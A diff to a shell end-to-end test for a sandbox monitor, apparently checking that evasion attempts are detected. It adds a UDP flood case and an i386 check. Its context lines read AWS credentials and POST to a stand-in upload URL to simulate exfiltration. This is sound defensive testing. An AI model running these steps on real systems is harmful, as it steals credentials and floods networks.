@@ -10,9 +10,10 @@
 #   fake private-key banner on the console  -> key body redacted
 #   secret in a terminal window title (OSC) -> token redacted
 #   run that tries to turn monitoring off   -> refused by the host policy floor
-# Not yet (need the kernel sensor, plan 5): killing the relay, io_uring and
-# 32-bit syscalls, user namespaces; event floods need a faster in-guest
-# generator than busybox.
+#   event flood (thousands of new flows/s)  -> counted (sensor.lost), sensor.health
+#   32-bit (i386) binaries                  -> cannot run (no IA32 emulation)
+# The kernel-sensor cases (killing the relay, io_uring, user namespaces) are
+# in proc-e2e.sh.
 #
 # Usage: evasion-e2e.sh <nanosb binary>
 set -euo pipefail
@@ -44,7 +45,7 @@ SH
 )
 B64=$(printf '%s' "$SCRIPT" | base64 | tr -d '\n')
 "$BIN" run --name "$NAME" --exec --detach --timeout 320 -e "S=$B64" \
-  docker.io/library/alpine:latest /bin/sh -c 'echo $S|base64 -d|sh'
+  docker.io/library/python:3.12-alpine /bin/sh -c 'echo $S|base64 -d|sh'
 for _ in $(seq 1 60); do grep -q '"exec_ready": *true' "$SBX/state.json" 2>/dev/null && break; sleep 1; done
 grep -q '"exec_ready": *true' "$SBX/state.json" || { echo "FAIL: exec channel never ready"; exit 1; }
 sleep 8   # let the workload's probes finish
@@ -52,6 +53,15 @@ sleep 8   # let the workload's probes finish
 # Credential read, then an upload to a destination on the internet.
 "$BIN" exec "$NAME" -- cat /root/.aws/credentials >/dev/null
 "$BIN" exec "$NAME" -- wget -q -T 5 -O /dev/null --post-data=x http://example.com/upload || true
+# Flood: 40k new UDP flows in about a second, far above the per-source rate.
+"$BIN" exec "$NAME" -- python3 -c '
+import socket, time
+s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+t = time.time()
+for p in range(20000, 60000):
+    try: s.sendto(b"x", ("203.0.113.7", p))
+    except OSError: pass
+print("flood_secs=%.2f" % (time.time() - t))' || true
 sleep 3
 "$BIN" stop "$NAME" >/dev/null 2>&1 || true
 for _ in $(seq 1 30); do grep -q '"state": *"stopped"' "$SBX/state.json" 2>/dev/null && break; sleep 1; done
@@ -69,11 +79,21 @@ NANOSB_MONITOR_POLICY="$POLICY_DIR/policy.yml" "$BIN" run --name "$NAME-off" --n
 OFF_RC=$?
 set -e
 "$BIN" rm -f "$NAME-off" >/dev/null 2>&1 || true
+
+# 32-bit binaries: an i386 rootfs must not run; the same command on x86_64 does.
+set +e
+"$BIN" run --name "$NAME-i386" --timeout 60 docker.io/i386/alpine:latest /bin/true > /tmp/evasion-i386.log 2>&1
+I386_RC=$?
+"$BIN" run --name "$NAME-x64" --timeout 60 docker.io/library/alpine:latest /bin/true > /dev/null 2>&1
+X64_RC=$?
+set -e
+"$BIN" rm -f "$NAME-i386" >/dev/null 2>&1 || true; "$BIN" rm -f "$NAME-x64" >/dev/null 2>&1 || true
+echo "--- i386 run (exit $I386_RC), x86_64 run (exit $X64_RC):"; tail -3 /tmp/evasion-i386.log
 echo "--- --no-monitor under policy (exit $OFF_RC):"; tail -3 /tmp/evasion-off.log
 
-python3 - "$SBX" "$OFF_RC" "$KEYBODY" "$GHTOKEN" "$AWSKEY" <<'PY'
+python3 - "$SBX" "$OFF_RC" "$I386_RC" "$X64_RC" "$KEYBODY" "$GHTOKEN" "$AWSKEY" <<'PY'
 import json, os, sys
-sbx, off_rc, *secrets = sys.argv[1], int(sys.argv[2]), *sys.argv[3:]
+sbx, off_rc, i386_rc, x64_rc, *secrets = sys.argv[1], int(sys.argv[2]), int(sys.argv[3]), int(sys.argv[4]), *sys.argv[5:]
 fail = []
 def need(c, what):
     print(("ok   " if c else "FAIL ") + what)
@@ -94,6 +114,12 @@ for name, sub in [("activity directory", "activity"), ("supervisor logs", "logs"
             if s.encode() in open(os.path.join(root, f), "rb").read()]
     need(not hits, f"key body, window-title token and AWS key absent from the {name} {hits}")
 off_log = open("/tmp/evasion-off.log").read()
+lost = [e for e in ev if e["kind"] == "sensor.lost"]
+need(any(e.get("source") == "host" and "net" in (e.get("rate_limited") or {}) for e in lost)
+     or any(e.get("source") == "net" for e in lost),
+     f"flood is counted, not silently lost ({[{k: e.get(k) for k in ('source','rate_limited','count')} for e in lost][:3]})")
+need("sensor.health" in offline, "flood -> sensor.health finding")
+need(x64_rc == 0 and i386_rc != 0, f"32-bit binaries cannot run (i386 exit {i386_rc}, x86_64 exit {x64_rc})")
 need(off_rc != 0 and "requires activity monitoring" in off_log,
      f"--no-monitor refused by the host policy floor (exit {off_rc})")
 sys.exit(1 if fail else 0)
